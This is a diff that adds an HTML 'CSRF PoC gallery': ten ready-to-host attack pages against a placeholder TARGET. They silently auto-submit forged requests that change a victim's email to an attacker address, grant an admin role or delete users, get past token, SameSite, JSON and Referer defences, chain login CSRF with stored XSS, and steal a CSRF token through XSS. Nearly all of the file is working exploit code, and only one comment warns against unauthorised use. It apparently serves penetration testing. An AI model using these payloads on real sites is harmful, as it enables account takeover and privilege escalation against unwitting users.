@@ -1,0 +1,107 @@
+<!-- CSRF PoC gallery. Each block is standalone — copy one, set action/params, host it, and load it
+     in a SEPARATE authenticated (victim) browser session. history.pushState hides the attacker path.
+     Never run destructive actions on real accounts without authorization. -->
+
+<!-- ================= 1. Auto-submit POST form (the workhorse) ================= -->
+<html><body>
+  <script>history.pushState('', '', '/')</script>
+  <form action="https://TARGET/my-account/change-email" method="POST" id="f">
+    <input type="hidden" name="email" value="attacker@evil.example" />
+    <!-- add other body params as hidden inputs -->
+  </form>
+  <script>document.getElementById('f').submit()</script>
+</body></html>
+
+<!-- ================= 2. Missing/empty token (send csrf= or drop it entirely) ================= -->
+<html><body>
+  <form action="https://TARGET/admin/users/role" method="POST">
+    <input type="hidden" name="username" value="guest" />
+    <input type="hidden" name="role" value="admin" />
+    <input type="hidden" name="csrf" value="" />          <!-- empty; or remove this line to omit -->
+  </form>
+  <script>history.pushState('', '', '/'); document.forms[0].submit()</script>
+</body></html>
+
+<!-- ================= 3. GET-based (method-conditioned bypass / SameSite=Lax survives) ================= -->
+<img src="https://TARGET/account/settings?newEmail=attacker@evil.example" style="display:none">
+<!-- or a GET form: -->
+<form method="GET" action="https://TARGET/email/change-email">
+  <input type="hidden" name="email" value="attacker@evil.example" />
+</form>
+<script>document.forms[0]&&document.forms[0].submit()</script>
+
+<!-- ================= 4. JSON endpoint via enctype=text/plain (no preflight) ================= -->
+<!-- Body serializes to: {"phone":"01111111118","a":"=..."} — server that trusts parsed JSON accepts it -->
+<html><head><meta name="referrer" content="unsafe-url"></head><body>
+  <script>history.pushState('', '', '/')</script>
+  <form name="j" method="POST" action="https://TARGET/phone.json" enctype="text/plain">
+    <input name='{"phone":"01111111118","a":"' value='"}'>
+  </form>
+  <script>
+    history.pushState('', '', '/anything@account.TARGET')  <!-- domain-confusion for Referer/Origin check -->
+    document.forms[0].submit()
+  </script>
+</body></html>
+
+<!-- ================= 5. Double-submit / token-in-cookie via CRLF Set-Cookie ================= -->
+<!-- Requires a CRLF/header-injection on TARGET so the img response sets the csrf cookie to a value you
+     also put in the form. Fails if the token is bound to the SESSION cookie (you'd attack yourself). -->
+<html><body>
+  <script>history.pushState('', '', '/')</script>
+  <form action="https://TARGET/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="attacker@evil.example" />
+    <input type="hidden" name="csrf" value="KNOWNVALUE" />
+  </form>
+  <img src="https://TARGET/?search=x%0d%0aSet-Cookie:%20csrf=KNOWNVALUE"
+       onerror="document.forms[0].submit();" />
+</body></html>
+
+<!-- ================= 6. Login CSRF (force victim into attacker's account) -> chain stored XSS ================= -->
+<html><body>
+  <form action="https://TARGET/login" method="POST">
+    <input type="hidden" name="username" value="attacker@evil.example" />
+    <input type="hidden" name="password" value="StrongPass123!" />
+  </form>
+  <script>
+    history.pushState('', '', '/');
+    document.forms[0].submit();
+    // then: location = 'https://TARGET/app/inbox'  // page holding attacker's stored XSS
+  </script>
+</body></html>
+
+<!-- ================= 7. POST via hidden iframe (no page reload) ================= -->
+<html><body>
+  <iframe style="display:none" name="csrfframe"></iframe>
+  <form method="POST" action="https://TARGET/change-email" id="f" target="csrfframe">
+    <input type="hidden" name="email" value="attacker@evil.example"
+           autofocus onfocus="f.submit();" />
+  </form>
+  <script>document.forms[0].submit()</script>
+</body></html>
+
+<!-- ================= 8. _method override (reach PUT/DELETE via POST) ================= -->
+<form method="POST" action="https://TARGET/users/delete">
+  <input type="hidden" name="username" value="admin">
+  <input type="hidden" name="_method" value="DELETE">
+</form>
+<script>document.forms[0].submit()</script>
+
+<!-- ================= 9. Clickjacking test (is the action framable?) ================= -->
+<html><body>
+  <p>If the iframe below renders the target UI, it's framable (no X-Frame-Options / CSP frame-ancestors).</p>
+  <iframe src="https://TARGET/my-account" width="800" height="600"></iframe>
+</body></html>
+
+<!-- ================= 10. Steal CSRF token via same-origin XSS, then POST (needs an XSS on TARGET) ================= -->
+<script>
+  var GET_URL = "https://TARGET/my-account", POST_URL = "https://TARGET/my-account/change-email";
+  var g = new XMLHttpRequest(); g.responseType = "document"; g.withCredentials = true;
+  g.open("GET", GET_URL, true);
+  g.onload = function () {
+    var token = g.response.querySelector('input[name=csrf]').value;
+    var p = new XMLHttpRequest(); p.open("POST", POST_URL, true); p.withCredentials = true;
+    p.setRequestHeader("Content-type", "application/x-www-form-urlencoded");
+    p.send("email=attacker@evil.example&csrf=" + encodeURIComponent(token));
+  };
+  g.send(null);
+</script>
